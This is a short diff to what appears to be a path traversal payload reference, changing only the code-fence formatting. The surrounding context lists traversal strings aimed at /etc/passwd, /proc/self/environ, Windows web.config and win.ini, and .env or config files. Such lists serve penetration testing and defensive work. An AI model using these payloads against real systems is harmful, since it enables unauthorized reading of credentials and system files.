@@ -153,7 +153,7 @@ done
 
 **Linux / Python:**
 
-```
+```text
 ../../../../../../etc/passwd
 ../../../../../../proc/self/environ
 ../../../../../../proc/self/cmdline
@@ -168,7 +168,7 @@ done
 
 **Windows / IIS:**
 
-```
+```text
 ..%5c..%5c..%5c..%5cwindows\win.ini
 ..%5c..%5c..%5cweb.config
 ..%5c..%5c..%5cinetpub\wwwroot\web.config
@@ -178,7 +178,7 @@ done
 
 **Generic configs:**
 
-```
+```text
 ../../../../../../.env
 ../../../../../../config.yaml
 ../../../../../../config.json
